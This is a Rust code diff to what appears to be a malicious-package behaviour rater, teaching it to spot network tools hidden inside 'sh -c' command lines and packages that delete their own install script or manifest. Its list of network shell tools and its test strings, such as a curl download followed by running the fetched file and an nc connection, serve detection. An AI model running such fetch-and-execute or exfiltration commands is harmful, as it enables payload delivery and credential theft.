@@ -186,6 +186,35 @@ const NETWORK_TOOLS: &[&str] = &[
     "curl", "wget", "nc", "ncat", "netcat", "socat", "ssh", "scp", "sftp", "ftp", "telnet",
 ];
 
+/// How a shell shows up when it is handed a command line.
+pub const SHELLS: [&str; 3] = ["sh -c ", "bash -c ", "dash -c "];
+
+/// The network tool a command runs, looking inside shell command lines too:
+/// `sh -c "cd x && curl …"` is as much a download as `curl …`. The second
+/// value tells whether it was found inside one.
+fn network_tool(command: &str) -> Option<(&'static str, bool)> {
+    /// Words that can stand in front of the program that really runs.
+    const PREFIXES: [&str; 11] = [
+        "nohup", "exec", "sudo", "env", "time", "command", "if", "then", "else", "do", "!",
+    ];
+    let known = |word: &str| {
+        let word = word.trim_matches(|c| c == '"' || c == '\'');
+        let name = word.rsplit('/').next().unwrap_or(word);
+        NETWORK_TOOLS.iter().copied().find(|tool| *tool == name)
+    };
+    let Some(script) = SHELLS.iter().find_map(|s| command.strip_prefix(s)) else {
+        return known(command.split_whitespace().next()?).map(|tool| (tool, false));
+    };
+    script
+        .split([';', '&', '|', '(', ')', '{', '}', '`', '\n'])
+        .filter_map(|part| {
+            part.split_whitespace()
+                .find(|word| !word.contains('=') && !PREFIXES.contains(word))
+        })
+        .find_map(known)
+        .map(|tool| (tool, true))
+}
+
 /// How alarming is it that a package *started* doing this?
 pub fn rate(b: &Behavior) -> (Severity, String) {
     let t = b.target.as_str();
@@ -222,6 +251,18 @@ pub fn rate(b: &Behavior) -> (Severity, String) {
                     Severity::Critical,
                     format!("{verb} a file that runs code at login or on a schedule"),
                 )
+            } else if t.starts_with("node_modules/") {
+                // Only recorded for a package's own manifest and script.
+                (
+                    Severity::High,
+                    if !t.ends_with("/package.json") {
+                        "deletes its own script after starting it".into()
+                    } else if b.kind == Kind::Write {
+                        "replaces its own manifest, which hides what ran on install".into()
+                    } else {
+                        "deletes its own manifest, which hides what ran on install".into()
+                    },
+                )
             } else if t.starts_with("~/") || t == "~" {
                 (Severity::High, format!("{verb} in the home directory"))
             } else if t.starts_with(WORK) {
@@ -237,17 +278,17 @@ pub fn rate(b: &Behavior) -> (Severity, String) {
             Severity::Critical,
             "sends a planted secret out: proof that credentials are being stolen".into(),
         ),
-        Kind::Exec => {
-            let program = t.split_whitespace().next().unwrap_or("");
-            if NETWORK_TOOLS.contains(&program) {
-                (
-                    Severity::Critical,
-                    format!("runs the network tool `{program}`"),
-                )
-            } else {
-                (Severity::Medium, "starts a new process".into())
-            }
-        }
+        Kind::Exec => match network_tool(t) {
+            Some((tool, false)) => (
+                Severity::Critical,
+                format!("runs the network tool `{tool}`"),
+            ),
+            Some((tool, true)) => (
+                Severity::Critical,
+                format!("runs the network tool `{tool}` through a shell"),
+            ),
+            None => (Severity::Medium, "starts a new process".into()),
+        },
     }
 }
 
@@ -339,6 +380,36 @@ mod tests {
             Severity::Critical
         );
         assert_eq!(rate(&b(Kind::Exec, "node build.js")).0, Severity::Medium);
+        for hidden in [
+            "sh -c curl -o /tmp/* -d x -s http://x && nohup python3 /tmp/* &",
+            "bash -c cd build; /usr/bin/wget -q http://x",
+            "sh -c TOKEN=1 nohup nc x 80",
+            "sh -c node x.js || (curl http://x)",
+        ] {
+            assert_eq!(
+                rate(&b(Kind::Exec, hidden)).0,
+                Severity::Critical,
+                "{hidden}"
+            );
+        }
+        for harmless in [
+            "sh -c node curl.js",
+            "sh -c echo curl",
+            "sh -c node-gyp rebuild --with=curl",
+            "node curl",
+        ] {
+            assert_eq!(
+                rate(&b(Kind::Exec, harmless)).0,
+                Severity::Medium,
+                "{harmless}"
+            );
+        }
+        let (severity, why) = rate(&b(Kind::Write, "node_modules/x/package.json"));
+        assert_eq!(severity, Severity::High);
+        assert!(why.starts_with("replaces its own manifest"));
+        let (severity, why) = rate(&b(Kind::Delete, "node_modules/x/setup.js"));
+        assert_eq!(severity, Severity::High);
+        assert!(why.starts_with("deletes its own script"));
         assert_eq!(
             rate(&b(Kind::Read, "~/.aws/credentials")).0,
             Severity::Critical
